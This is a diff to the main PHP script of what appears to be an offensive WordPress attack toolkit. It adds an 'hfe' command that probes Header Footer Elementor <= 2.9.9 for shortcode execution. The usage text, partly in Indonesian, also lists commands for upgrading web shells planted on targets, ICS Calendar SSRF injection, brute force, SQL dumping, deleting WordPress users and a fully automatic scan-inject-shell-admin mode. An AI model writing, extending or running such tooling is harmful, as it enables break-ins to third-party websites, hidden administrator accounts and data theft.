@@ -17,7 +17,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '3.6.1');
+define('BBHX_VERSION', '3.7.0');
 
 $G = [
     'color' => true,
@@ -43,6 +43,7 @@ require __DIR__ . '/lib/mod-wprocket.php';
 require __DIR__ . '/lib/mod-locateandfilter.php';
 require __DIR__ . '/lib/mod-icscalendar.php';
 require __DIR__ . '/lib/mod-nasa-fonts.php';
+require __DIR__ . '/lib/mod-hfe.php';
 require __DIR__ . '/lib/auto.php';
 require __DIR__ . '/lib/mod-wp2shell.php';
 require __DIR__ . '/lib/login.php';
@@ -84,6 +85,7 @@ function usage() {
     upgrade   Upgrade shell lama di target jadi shell v4 (kunci baru)
     ics       ICS Calendar <= 12.3.2 unauth AJAX args injection (SSRF/feed + opsi)
               [--page PATH] [--args-key HEX] [--view V] [--title T] [--ics-url URL] [--overwrite]
+    hfe       Probe read-only Header Footer Elementor <= 2.9.9 (WPSEC-2026-6703 shortcode exec via search)
     auto      FULL AUTO: scan -> plan -> inject (shell/admin/reset/info) -> info -> cmd -> laporan
               [--only a,b] [--skip a,b] [--dry-run] [--auto-cmd CMD]
     exploit   alias dari auto (scan + inject sekaligus)
@@ -190,7 +192,7 @@ function parse_args(array $argv) {
     ];
     $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'panel', 'info', 'ls', 'pull', 'push', 'sql', 'dump',
         'wpadmin', 'wpusers', 'wpuserdel', 'wpplugins', 'wpplugin', 'wpthemes', 'wpposts', 'wppost', 'wpconfig', 'wpcli',
-        'upgrade', 'ics', 'auto', 'exploit', 'selftest'];
+        'upgrade', 'ics', 'hfe', 'auto', 'exploit', 'selftest'];
     $i = 1; $n = count($argv);
     while ($i < $n) {
         $a = $argv[$i];
@@ -306,6 +308,7 @@ try {
         case 'wpcli':    cmd_wpcli($h, $opts); break;
         case 'upgrade':  cmd_upgrade($h, $opts); break;
         case 'ics':      cmd_ics($h, $opts); break;
+        case 'hfe':      cmd_hfe($h, $opts); break;
         case 'auto':     cmd_auto($h, $opts); break;
         case 'exploit':  cmd_exploit($h, $opts); break;
         case 'selftest': cmd_selftest(); break;
